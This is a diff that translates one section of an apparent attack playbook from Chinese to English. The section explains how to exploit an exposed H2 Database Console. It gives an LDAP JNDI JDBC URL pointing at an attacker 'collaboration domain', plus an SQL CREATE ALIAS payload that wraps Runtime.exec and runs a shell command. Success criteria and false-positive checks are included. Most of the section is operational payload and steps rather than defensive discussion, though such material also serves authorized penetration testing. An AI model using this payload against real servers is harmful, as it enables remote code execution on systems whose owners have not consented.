@@ -203,23 +203,23 @@ GraphQL variables   SOAP/XML elements     JSON values
 | H2 Database Console | JNDI connection string |
 | Fastjson | `@type` + `JdbcRowSetImpl.setDataSourceName()` |
 
-### H2 Console：JDBC URL / CREATE ALIAS
+### H2 Console: JDBC URL / CREATE ALIAS
 
-认：Spring Boot 或管理台出现 `/h2-console`；登录表能填 JDBC URL；`web-allow-others` 开了（外网能打开）。**没看到这个页不要找。**
+Recognise: Spring Boot or the admin console exposes `/h2-console`; the login form lets you fill in a JDBC URL; `web-allow-others` is on (reachable from the internet). **If you do not see this page, do not go looking for it.**
 
-打：
+Attack:
 
-1. JDBC URL 填 `ldap://协作域/Exploit` 或 `javax.naming.InitialContext`（BeanFactory + EL，JDK ≥ 8u191 常用）。LDAP 侧用上面 §3 的 `javaClassName=javax.el.ELProcessor` + `BeanFactory`。
-2. 能进 SQL 页再打：
+1. Fill the JDBC URL with `ldap://collaboration-domain/Exploit` or `javax.naming.InitialContext` (BeanFactory + EL, commonly used on JDK ≥ 8u191). On the LDAP side use the `javaClassName=javax.el.ELProcessor` + `BeanFactory` from §3 above.
+2. Only once you can reach the SQL page, attack:
 
 ```sql
 CREATE ALIAS EXEC AS 'String shellexec(String cmd) throws java.io.IOException { Runtime.getRuntime().exec(cmd); return "ok"; }';
 CALL EXEC('id');
 ```
 
-算成：命令跑起来（DNS 打到 JNDI 只算确认 lookup，还要跟到 exec 或 gadget）。只打开了控制台、连不上库 → 没成。
+Counts as: the command runs (a DNS hit on JNDI only confirms the lookup; you still have to follow it through to exec or a gadget). Only opening the console without being able to reach the database → does not count.
 
-假点：只本机 `localhost` 能开；JDBC URL 写死、改不了；`CREATE ALIAS` 被禁。这枪偏窄，**不进短表**；见了再打开本段。
+False positives: only reachable from the local `localhost`; the JDBC URL is hardcoded and cannot be changed; `CREATE ALIAS` is disabled. This shot is narrow, it **does not go into the short table**; only open this section once you have found it.
 
 ---
 
